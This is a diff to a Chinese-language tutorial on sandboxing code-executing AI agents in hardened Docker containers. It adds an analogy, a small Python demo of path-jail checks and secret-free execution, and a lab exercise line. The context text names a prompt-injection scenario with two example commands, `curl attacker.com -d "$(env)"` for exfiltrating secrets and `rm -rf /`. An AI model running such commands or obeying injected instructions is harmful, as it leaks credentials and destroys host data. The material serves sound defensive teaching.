@@ -16,6 +16,36 @@ deliverable: 搭建加固 Docker 沙箱服务并通过红队自测（拦住 Fork
 
 > **Agent Infra 最不可妥协的安全底线**：只要你的 Coding Agent 或数据分析 Agent 具备“生成并运行 Python/Shell 代码”的能力，你就必须把模型生成的所有代码一律视为**敌对不可信代码（Untrusted Adversarial Code）**。即便用户本人是善意的，只要 Agent 读了一个含隐藏 Prompt Injection 的网页、GitHub Issue 或 CSV 文件，模型就可能乖乖执行 `curl attacker.com -d "$(env)"` 或 `rm -rf /`。物理切分 **Reasoning Plane（控制/推理面）** 与 **Execution Plane（隔离执行面）**，是现代 Agent 平台的第一道生死防线。
 
+## 0. 5 分钟零基础直觉（生活类比 + 极简可跑玩具）
+
+- **一句话大白话本质**：只要让 AI 自己写代码并运行，就必须把代码关进“没钥匙、没外网、装了限时闹钟和容量上限”的防爆隔离间里跑，绝不能让它在宿主机裸奔。
+- **生活类比**：化学实验课上拆未知来历的包裹，绝不会放在存放银行卡和身份证的办公桌上直接拆；而是放进无菌防爆手套箱（沙箱）里操作——箱子里不放任何私人物品（零密钥环境变量）、箱壁锁死不能伸手出去（路径牢笼 + 断网）、冒烟超时 2 秒自动断电（硬超时 + 输出截断）。
+- **极简可跑玩具（17 行体验“路径牢笼 + 命令拦截 + 限时截断”）**：
+
+```python
+import os, subprocess, sys
+from pathlib import Path
+
+root = Path(".").resolve()
+def check_path(req: str) -> Path:
+    real = Path(os.path.realpath(root / req))
+    if not real.is_relative_to(root):
+        raise PermissionError(f"拦截路径逃逸: {req}")
+    return real
+
+for p in ("demo.py", "../secret.env"):
+    try: print("放行:", check_path(p).name)
+    except PermissionError as e: print("拦住:", e)
+
+proc = subprocess.run([sys.executable, "-c", "print('A'*500)"], env={"PATH": os.environ.get("PATH", "")}, capture_output=True, text=True, timeout=1)
+print(f"剥离宿主密钥并截断输出 -> len={len(proc.stdout[:40])}, preview={proc.stdout[:12]}...")
+```
+
+- **进入本节前记住这 3 个词**：
+  1. **控制面 vs 执行面分离**：API Key 与数据库密码只留控制面，执行面沙箱里彻底零密钥。
+  2. **路径牢笼与 `realpath`**：绝不能只查字符串 `".."` 或 `startswith`，必须穿透符号链接做 `is_relative_to` 核验。
+  3. **四重资源封顶**：非特权用户 + 只读根文件系统 + 内存/进程数硬限额 + 断网与输出字节截断，全套配合防 Fork Bomb 与 OOM 反杀宿主机。
+
 ## 1. 为什么必须解决它？（第一性原理与真实痛点）
 
 许多初学者图省事，在 Agent 主进程里直接 `subprocess.run(["python", "-c", code])` 或用 `exec()` 加 AST 过滤，这在生产中几乎等于把宿主机 `root` 权限拱手送人：
@@ -321,6 +351,8 @@ if __name__ == "__main__":
 - [ ] 清楚标准 Docker/`runc` 容器的根本局限（共享宿主机 Linux 内核），明白何时必须升级到下一节的 gVisor 或 MicroVM
 
 ## 6. 本地动手 Lab（写进 ./labs/）
+
+> **Kata 快速开练（红→绿 TDD）**：打开 `./labs/exercise.py` 补全 `# TODO(Kata)`，运行 `python scripts/run-labs.py --node container-sandbox` 验证（参考实现 `--mode solution --no-record`，故障演练 `--mode bugs`）。
 
 ### Lab 1：实现生产级 `DockerSandboxManager` 与 HTTP/MCP 封装
 1. 在 `./labs/sandbox_manager.py` 中完善上文代码：补充 `read_file()`（同样校验路径穿越并限制最大读取字节数）、启动时自动清理残留 `managed_by=agent_sandbox` 孤儿容器、以及把 stdout/stderr 读取改为增量流式限长（防止 `proc.communicate()` 在输出尚未结束前就把宿主机内存撑爆）。
